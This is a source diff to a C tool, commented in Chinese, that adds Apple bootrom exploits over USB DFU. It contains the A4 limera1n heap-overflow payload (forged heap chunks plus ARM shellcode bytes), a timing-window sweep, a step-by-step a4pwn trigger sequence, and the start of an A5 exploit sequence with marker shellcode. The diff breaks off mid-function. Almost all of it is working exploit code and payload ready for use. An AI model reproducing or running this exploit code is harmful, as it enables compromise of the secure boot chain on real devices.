@@ -1686,23 +1686,48 @@ static int a9_stage_reset(void)
 static int a9_stage_setup(unsigned pad)
 {
     static unsigned char zeros[0x800];
-    unsigned long cc = 0, sent = 0, tmo_ms = 4;   /* gaster: usb_timeout(5)-1，轮转 4,5,0,1,2,3 */
-    int i;
+    static const unsigned long rot[6] = { 4000, 5000, 0, 1000, 2000, 3000 }; /* gaster: 4,5,0,1,2,3 ms 轮转 */
+    unsigned long cc = 0, sent = 0;
+    unsigned long d0 = 0, d1 = 0, dstep = 0;
+    int loops = 1, sweep = 0, nstep = 6, i, i_max;
+    const char *sw = getenv("A9_SETUP_SWEEP");   /* "from:to:step[:loops]" 单位 µs */
+
     memset(zeros, 0, sizeof(zeros));
-    for (i = 0; i < 30; i++) {
-        g_asyncDataLen = 0x800;
-        cc = async_ctrl(0x21, 1, 0, 0, 0x800, zeros, tmo_ms * 1000, &sent);
-        g_asyncDataLen = 0;
-        printf("   [SETUP] #%d tmo=%lums sent=0x%lX cc=%lu\n", i + 1, tmo_ms, sent, cc);
-        if (sent < pad) {
-            unsigned long c2 = 0;
-            do_ctrl_out(0x00, 0, 0, 0, (int)(pad - sent), zeros, &c2);
-            printf("   [SETUP] push %lu cc=%lu%s\n", (unsigned long)(pad - sent), c2,
-                   c2 == 6 ? " (STALL OK)" : "");
-            if (c2 == 6) return 1;
+    if (sw && sscanf(sw, "%lu:%lu:%lu:%d", &d0, &d1, &dstep, &loops) >= 3 && dstep > 0 && d1 >= d0) {
+        sweep = 1;
+        nstep = (int)((d1 - d0) / dstep) + 1;
+        i_max = nstep * (loops > 0 ? loops : 1);
+    } else {
+        i_max = 30;   /* gaster 无限重试，这里 30 次（5 轮） */
+    }
+    {
+        int pass;
+        for (pass = 0; pass < 2; pass++) {
+            if (pass == 1) {
+                /* gaster 的毫秒轮转在 xHCI 上命中不了窗口（实测 0ms→0、1ms→0x700+）：
+                   自动改用 µs 级扫描做兜底（用户自己给了 A9_SETUP_SWEEP 就只按它跑）。 */
+                if (sweep) break;
+                sweep = 1; d0 = 100; d1 = 1300; dstep = 50; loops = 1;
+                nstep = (int)((d1 - d0) / dstep) + 1;
+                i_max = nstep;
+            }
+            printf("   [SETUP] pad=0x%lX %s\n", pad, sweep && pass == 0 ? "sweep" : (pass == 1 ? "us-sweep(fallback)" : "gaster-rot"));
+            for (i = 0; i < i_max; i++) {
+                unsigned long delay_us = sweep ? (d0 + (unsigned long)(i % nstep) * dstep) : rot[i % nstep];
+                g_asyncDataLen = 0x800;
+                cc = async_ctrl(0x21, 1, 0, 0, 0x800, zeros, delay_us, &sent);
+                g_asyncDataLen = 0;
+                printf("   [SETUP] #%d delay=%luus sent=0x%lX cc=%lu\n", i + 1, delay_us, sent, cc);
+                if (sent < pad) {
+                    unsigned long c2 = 0;
+                    do_ctrl_out(0x00, 0, 0, 0, (int)(pad - sent), zeros, &c2);
+                    printf("   [SETUP] push %lu cc=%lu%s\n", (unsigned long)(pad - sent), c2,
+                           c2 == 6 ? " (STALL OK)" : "");
+                    if (c2 == 6) return 1;
+                }
+                do_ctrl_out(0x21, 1, 0, 0, 0x40, zeros, &cc);
+            }
         }
-        do_ctrl_out(0x21, 1, 0, 0, 0x40, zeros, &cc);
-        tmo_ms = (tmo_ms + 1) % 6;
     }
     return 0;
 }
@@ -2002,6 +2027,237 @@ static int apwn(unsigned long port)
         return 1;
     }
     return a_pwn_chip(port, c);
+}
+
+/* ================= A4（S5L8930 / iBoot-574.4）：limera1n（xHCI 版） =================
+   与 Services/Limera1n.cs 同一套载荷与时序（geohot 的 limera1n 堆溢出）：
+     CLRSTATUS → 1392B payload 一次 DNLOAD → 0xA1/1 读 1 字节
+     → 0x800 'A' 异步发、在数据阶段结束前 Stop EP 掐断
+     → 0x21/2 零长度 → 端口复位 → 零长 DNLOAD + 3×GETSTATUS → 端口复位 → 串号出现 PWND
+   xHCI 的中止是精确的：abortUs 这个窗口决定成败（WinUSB 那边只能量个大概）。
+   载荷 = 16 个伪造堆块 + shellcode（去掉 22 个占位字） + Constants574_4。 */
+static const unsigned char g_a4_payload_8930[1392] = {
+    0x05, 0x04, 0x00, 0x00, 0x01, 0x01, 0x00, 0x00, 0x01, 0x04, 0x00, 0x84, 0x9C, 0xBF, 0x03, 0x84,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0x05, 0x04, 0x00, 0x00, 0x01, 0x01, 0x00, 0x00, 0x01, 0x04, 0x00, 0x84, 0x9C, 0xBF, 0x03, 0x84,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0x05, 0x04, 0x00, 0x00, 0x01, 0x01, 0x00, 0x00, 0x01, 0x04, 0x00, 0x84, 0x9C, 0xBF, 0x03, 0x84,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0x05, 0x04, 0x00, 0x00, 0x01, 0x01, 0x00, 0x00, 0x01, 0x04, 0x00, 0x84, 0x9C, 0xBF, 0x03, 0x84,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0x05, 0x04, 0x00, 0x00, 0x01, 0x01, 0x00, 0x00, 0x01, 0x04, 0x00, 0x84, 0x9C, 0xBF, 0x03, 0x84,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0x05, 0x04, 0x00, 0x00, 0x01, 0x01, 0x00, 0x00, 0x01, 0x04, 0x00, 0x84, 0x9C, 0xBF, 0x03, 0x84,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0x05, 0x04, 0x00, 0x00, 0x01, 0x01, 0x00, 0x00, 0x01, 0x04, 0x00, 0x84, 0x9C, 0xBF, 0x03, 0x84,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0x05, 0x04, 0x00, 0x00, 0x01, 0x01, 0x00, 0x00, 0x01, 0x04, 0x00, 0x84, 0x9C, 0xBF, 0x03, 0x84,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0x05, 0x04, 0x00, 0x00, 0x01, 0x01, 0x00, 0x00, 0x01, 0x04, 0x00, 0x84, 0x9C, 0xBF, 0x03, 0x84,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0x05, 0x04, 0x00, 0x00, 0x01, 0x01, 0x00, 0x00, 0x01, 0x04, 0x00, 0x84, 0x9C, 0xBF, 0x03, 0x84,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0x05, 0x04, 0x00, 0x00, 0x01, 0x01, 0x00, 0x00, 0x01, 0x04, 0x00, 0x84, 0x9C, 0xBF, 0x03, 0x84,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0x05, 0x04, 0x00, 0x00, 0x01, 0x01, 0x00, 0x00, 0x01, 0x04, 0x00, 0x84, 0x9C, 0xBF, 0x03, 0x84,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0x05, 0x04, 0x00, 0x00, 0x01, 0x01, 0x00, 0x00, 0x01, 0x04, 0x00, 0x84, 0x9C, 0xBF, 0x03, 0x84,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0x05, 0x04, 0x00, 0x00, 0x01, 0x01, 0x00, 0x00, 0x01, 0x04, 0x00, 0x84, 0x9C, 0xBF, 0x03, 0x84,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0x05, 0x04, 0x00, 0x00, 0x01, 0x01, 0x00, 0x00, 0x01, 0x04, 0x00, 0x84, 0x9C, 0xBF, 0x03, 0x84,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0x05, 0x04, 0x00, 0x00, 0x01, 0x01, 0x00, 0x00, 0x01, 0x04, 0x00, 0x84, 0x9C, 0xBF, 0x03, 0x84,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC, 0xCC,
+    0x08, 0xE0, 0xC0, 0x46, 0xC0, 0x46, 0xC0, 0x46, 0xC0, 0x46, 0xC0, 0x46, 0xC0, 0x46, 0xC0, 0x46,
+    0xC0, 0x46, 0xC0, 0x46, 0x79, 0x46, 0x04, 0x39, 0x3F, 0x48, 0x88, 0x42, 0x05, 0xD0, 0x3F, 0x4A,
+    0x3F, 0x4B, 0x98, 0x47, 0x3C, 0x4B, 0x01, 0x33, 0x18, 0x47, 0x3E, 0x48, 0x85, 0x46, 0x01, 0x20,
+    0x01, 0x21, 0x00, 0x22, 0x3C, 0x4B, 0x98, 0x47, 0x00, 0x20, 0x3C, 0x4B, 0x98, 0x47, 0x3C, 0x48,
+    0x30, 0xA1, 0x78, 0x22, 0x3B, 0x4B, 0x98, 0x47, 0x3B, 0x4B, 0x3C, 0x48, 0x3C, 0x49, 0x98, 0x47,
+    0x04, 0x1C, 0x3C, 0x49, 0x08, 0x68, 0x00, 0x22, 0x0A, 0x60, 0x3B, 0x4B, 0x98, 0x47, 0x00, 0x2C,
+    0xF2, 0xDB, 0x36, 0x4D, 0x28, 0x68, 0x39, 0x49, 0x88, 0x42, 0x0F, 0xD1, 0xA8, 0x68, 0xE9, 0x68,
+    0x2A, 0x69, 0x6B, 0x69, 0xAC, 0x69, 0x00, 0x94, 0xEC, 0x69, 0x01, 0x94, 0x2C, 0x6A, 0x02, 0x94,
+    0x6C, 0x68, 0xA0, 0x47, 0x68, 0x60, 0x00, 0x21, 0x29, 0x60, 0xDD, 0xE7, 0x2B, 0x48, 0x21, 0x1C,
+    0x00, 0x22, 0x2F, 0x4B, 0x98, 0x47, 0x00, 0x28, 0xD6, 0xD0, 0x28, 0x4B, 0x00, 0x93, 0x01, 0x94,
+    0x04, 0x1C, 0x69, 0x46, 0x01, 0xAA, 0x00, 0xF0, 0x09, 0xF8, 0x18, 0xB9, 0x23, 0x49, 0x00, 0x22,
+    0x28, 0x4B, 0x98, 0x47, 0x20, 0x1C, 0x28, 0x4B, 0x98, 0x47, 0xC5, 0xE7, 0xF0, 0xB5, 0x5E, 0x46,
+    0x55, 0x46, 0x44, 0x46, 0x70, 0xB4, 0x06, 0xAF, 0x24, 0x4C, 0x6D, 0x46, 0x2D, 0x1B, 0xAD, 0x46,
+    0x00, 0x23, 0x23, 0x4C, 0x2C, 0x19, 0x23, 0x60, 0x04, 0x92, 0x05, 0x91, 0x06, 0x93, 0x0E, 0x68,
+    0x8A, 0x46, 0x9B, 0x46, 0x16, 0x49, 0x88, 0x46, 0x42, 0x68, 0x8A, 0x42, 0x07, 0xDC, 0x90, 0x46,
+    0x20, 0x1C, 0x31, 0x1C, 0x1B, 0x4C, 0xA0, 0x47, 0x04, 0x1C, 0x1B, 0x4B, 0x0C, 0xB1, 0x01, 0x24,
+    0x1A, 0x4B, 0x18, 0x47, 0x20, 0x50, 0x57, 0x4E, 0x44, 0x3A, 0x5B, 0x6C, 0x69, 0x6D, 0x65, 0x72,
+    0x61, 0x31, 0x6E, 0x5D, 0x00, 0x00, 0x00, 0x00, 0x00, 0x98, 0x03, 0x84, 0x00, 0x04, 0x00, 0x00,
+    0xDC, 0x84, 0x00, 0x00, 0x00, 0xC0, 0x03, 0x84, 0x8D, 0x4E, 0x00, 0x00, 0x0D, 0x69, 0x00, 0x00,
+    0xE0, 0xE0, 0x02, 0x84, 0xC9, 0x90, 0x00, 0x00, 0x85, 0x4C, 0x00, 0x00, 0x00, 0x00, 0x00, 0x84,
+    0x00, 0xC0, 0x02, 0x00, 0xCC, 0xDB, 0x02, 0x84, 0x95, 0x3B, 0x00, 0x00, 0x63, 0x65, 0x78, 0x65,
+    0x69, 0x74, 0x00, 0x00, 0x5D, 0x5A, 0x00, 0x00, 0x51, 0x74, 0x00, 0x00, 0x68, 0x00, 0x00, 0x00,
+    0x64, 0x00, 0x00, 0x00, 0x2D, 0x41, 0x00, 0x00, 0xDB, 0x46, 0x00, 0x00, 0xDB, 0x47, 0x00, 0x00,
+};
+
+/* a4win <port>：量 A4 limera1n“0x800 'A' 传输”的时间窗口（µs 阶梯）。
+   只做 payload + 反复 CLRSTATUS/abort，不做状态推进（不会把设备推进 state 8 重启）。 */
+static int a4win_cmd(unsigned long port)
+{
+    static const unsigned long ladder[] = { 400, 800, 1200, 1600, 2000, 3000, 4000, 5000,
+                                            6000, 8000, 10000, 12000, 16000, 20000, 30000 };
+    unsigned long die[2];
+    unsigned char ser[512], st[8];
+    unsigned long cc = 0, sent = 0;
+    static unsigned char big[0x800];
+    DWORD g = 0;
+    unsigned i, n = (unsigned)(sizeof(ladder) / sizeof(ladder[0]));
+
+    memset(big, 'A', sizeof(big));
+    die[0] = port; die[1] = 0x103;
+    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, &g);
+    Sleep(300);
+    ZeroMemory(ser, sizeof(ser));
+    read_serial(ser, sizeof(ser));
+    printf("[a4win] dev: %s\n", ser[0] ? ser : "(读不到)");
+    if (!strstr(ser, "CPID:8930") || !strstr(ser, "574.4")) { printf("  不是 8930/574.4\n"); return 1; }
+    if (strstr(ser, "PWND:[")) { printf("  已经 pwned\n"); return 0; }
+
+    cc = 0;
+    do_ctrl_out(0x21, 4, 0, 0, 0, NULL, &cc);
+    cc = 0;
+    do_ctrl_out(0x21, 1, 0, 0, 1392, g_a4_payload_8930, &cc);
+    ZeroMemory(st, sizeof(st));
+    do_ctrl(0xA1, 1, 0, 0, 1, st, &cc);
+    printf("  payload done cc=%lu\n", cc);
+
+    for (i = 0; i < n; i++) {
+        unsigned long t = ladder[i];
+        cc = 0;
+        do_ctrl_out(0x21, 4, 0, 0, 0, NULL, &cc);
+        sent = 0;
+        g_asyncDataLen = 0x800;
+        cc = async_ctrl(0x21, 1, 0, 0, 0x800, big, t, &sent);
+        g_asyncDataLen = 0;
+        printf("  t=%5luus sent=0x%-5lX cc=%lu\n", t, sent, cc);
+        if (sent >= 0x800) { printf("  => 到 %luus 已整块传完（上界）\n", t); break; }
+    }
+    return 0;
+}
+
+static int a4pwn_cmd(unsigned long port, unsigned long abortUs)
+{
+    unsigned long die[2];
+    unsigned char ser[512], st[8];
+    unsigned long cc = 0, sent = 0;
+    static unsigned char big[0x800];
+    DWORD g = 0;
+    int i;
+
+    memset(big, 'A', sizeof(big));
+    die[0] = port; die[1] = 0x103;
+    printf("[a4pwn] port=%lu abortUs=%lu\n", port, abortUs);
+
+    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, &g);
+    Sleep(300);
+    ZeroMemory(ser, sizeof(ser));
+    read_serial(ser, sizeof(ser));
+    printf("  dev: %s\n", ser[0] ? ser : "(读不到)");
+    if (strstr(ser, "PWND:[")) { printf("  已经是 pwned DFU\n"); return 0; }
+    if (!strstr(ser, "CPID:8930")) { printf("  不是 8930，停手\n"); return 1; }
+    if (!strstr(ser, "574.4")) { printf("  iBoot 不是 574.4（常量表只配了这一个）\n"); return 1; }
+
+    /* 1. CLRSTATUS：状态机归零 */
+    ZeroMemory(&cc, sizeof(cc));
+    do_ctrl_out(0x21, 4, 0, 0, 0, NULL, &cc);
+    printf("  [1] clrstatus cc=%lu\n", cc);
+
+    /* 2. 载荷：1392B 一次 DNLOAD（wValue=0） */
+    cc = 0;
+    do_ctrl_out(0x21, 1, 0, 0, 1392, g_a4_payload_8930, &cc);
+    printf("  [2] payload 1392 cc=%lu resid=0x%lX\n", cc, g_lastResid);
+
+    /* 3. 0xA1/1 读 1 字节（ipwndfu 原样） */
+    ZeroMemory(st, sizeof(st));
+    cc = 0;
+    do_ctrl(0xA1, 1, 0, 0, 1, st, &cc);
+    printf("  [3] a1/1 cc=%lu b=%02X\n", cc, st[0]);
+
+    /* 4. 触发：0x800 'A'，abortUs 后 Stop EP（等价 libusb 的 cancel） */
+    cc = 0; sent = 0;
+    g_asyncDataLen = 0x800;
+    cc = async_ctrl(0x21, 1, 0, 0, 0x800, big, abortUs, &sent);
+    g_asyncDataLen = 0;
+    printf("  [4] overflow cc=%lu sent=0x%lX abort=%luus\n", cc, sent, abortUs);
+
+    /* 5. 0x21/2 零长度（参考实现预期这里出错） */
+    cc = 0;
+    do_ctrl_out(0x21, 2, 0, 0, 0, NULL, &cc);
+    printf("  [5] upload0 cc=%lu\n", cc);
+
+    /* 6. 端口复位 → 重新枚举 */
+    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, &g);
+    Sleep(300);
+    ZeroMemory(ser, sizeof(ser));
+    read_serial(ser, sizeof(ser));
+    printf("  [6] reset#1: %s\n", ser[0] ? ser : "(读不到)");
+
+    /* 7. 零长度 DNLOAD（请求镜像校验）+ 3×GETSTATUS */
+    cc = 0;
+    do_ctrl_out(0x21, 1, 0, 0, 0, NULL, &cc);
+    printf("  [7] dnload0 cc=%lu\n", cc);
+    for (i = 0; i < 3; i++) {
+        ZeroMemory(st, sizeof(st));
+        cc = 0;
+        do_ctrl(0xA1, 3, 0, 0, 6, st, &cc);
+        printf("      gs%d cc=%lu state=%u\n", i + 1, cc, st[4]);
+        Sleep(60);
+    }
+
+    /* 8. 再复位一次 → 等串号带 PWND 重新枚举。
+       pwn 成功后设备重新枚举要 20~40 秒（测过一次 8ms 成功、12s 内没等到就判了失败）。
+       等待期间每 8 轮重新触发一次端口枚举。 */
+    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, &g);
+    Sleep(400);
+    for (i = 0; i < 120; i++) {          /* 最多约 60 秒 */
+        ZeroMemory(ser, sizeof(ser));
+        read_serial(ser, sizeof(ser));
+        if (strstr(ser, "PWND:[")) { printf("  ==> PWND: %s\n", ser); return 0; }
+        if ((i % 8) == 7) {
+            ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, &g);
+            Sleep(200);
+        }
+        if (i < 4 || (i % 20) == 0) printf("  wait[%d]: %s\n", i + 1, ser[0] ? ser : "(读不到)");
+        Sleep(400);
+    }
+    printf("  ==> 失败：串号里没有 PWND\n");
+    return 2;
 }
 
 /* ================= A7：checkra1n / iPwnder32 路线 =================
@@ -3208,6 +3464,230 @@ static int a5x_try_once(unsigned long K, int pads, int verbose)
     }
     if (verbose) printf("  [try] after trigger: %s\n", ser[0] ? ser : "(读不到)");
     return 0;
+}
+
+
+/* ============ A5 完整 a5mate 序列（2026-12-26，按仿真验证的顺序） ============
+   仿真(a5emu_fullwin.py，含真机 boot 前置 0x98 分配)验证成功的步骤：
+     halt(02/03) -> 620x GET_DESCRIPTOR(wLength=0x80) 挂起请求 -> no_leak(0x81)
+     -> USB reset -> 21/01 w=0x40 + OUT 0x40 -> ZLP -> GET_STATUS x2
+     -> 21/01 w=0x680 + 25 包(0x640) -> USB reset(DFU 退出->重入)
+     -> 等重枚举 -> no_leak(0x81) -> 00/00 w=0x40 + overwrite(64)
+     -> 21/01 w=0x280 + payload(640) -> USB reset(触发 callback) -> 查 PWND
+
+   布局：重入后新 io_buf = 旧 io_buf - 0x240（boot 的 0x98 前置分配改变了
+   分配器选择），victim(GET_DESCRIPTOR 0x81 的请求) 落在 旧 io_buf+0x660
+   （块头 +0x640，callback +0x674 被 overwrite[0x34] 写成 0x34000000）。 */
+
+/* A5 stage3 标记代码（ARM 模式 64B，位置无关）：
+     ldr r0,=0x3402DE00 ; 把串号 ASCII 首 4 字节改成 "PWND"
+     blx 0x7BFD          ; 0x7bfc() 用当前串号缓冲新建一个字符串描述符（槽位 2..9）
+     strb r0,[0x3402C1A8]; 设备描述符 iSerialNumber = 新槽位
+     return 0
+   与真实 payload 走同一条 0x803c 拷贝 + callback 路径，只验证“打没打中/跳没跳”。 */
+static const unsigned char g_a5_marker64[0x40] = {
+    0x10, 0x40, 0x2D, 0xE9, 0x0C, 0x00, 0x9F, 0xE5,
+    0x09, 0x10, 0xA0, 0xE3, 0x00, 0x10, 0xC0, 0xE5,
+    0x00, 0x00, 0xA0, 0xE3, 0x10, 0x80, 0xBD, 0xE8,
+    0xA8, 0xC1, 0x02, 0x34, 0x00, 0x00, 0x00, 0x00,
+    0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+    0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+    0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00,
+    0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00, 0x00
+};
+
+static int a5mate_cmd(unsigned long port)
+{
+    unsigned long die[2] = { port, 0x103 };
+    unsigned long cc = 0, sent = 0;
+    unsigned char buf[0x100];
+    static unsigned char data[0x1000];
+    char ser[256];
+    int i;
+    const unsigned char *payload = g_a5_payload_8942;
+    int leaks = getenv("A5MATE_LEAKS") ? atoi(getenv("A5MATE_LEAKS")) : 620;
+    unsigned long gap = getenv("A5X_LEAK_GAP") ? strtoul(getenv("A5X_LEAK_GAP"), NULL, 10) : 1000;
+    unsigned long padWait = getenv("A5X_PAD_WAIT") ? strtoul(getenv("A5X_PAD_WAIT"), NULL, 10) : 1000;
+    unsigned long rst1 = getenv("A5MATE_RST1_MS") ? strtoul(getenv("A5MATE_RST1_MS"), NULL, 10) : 30;
+    unsigned long rst2 = getenv("A5MATE_RST2_MS") ? strtoul(getenv("A5MATE_RST2_MS"), NULL, 10) : 200;
+    unsigned long settle = getenv("A5X_SETTLE_MS") ? strtoul(getenv("A5X_SETTLE_MS"), NULL, 10) : 0;
+    int noRebuild = getenv("A5MATE_NO_REBUILD") != NULL;
+
+    ser[0] = 0;
+    die[0] = port; die[1] = 0x103;
+
+    if (settle) { printf("  settle %lums\n", settle); Sleep((DWORD)settle); }
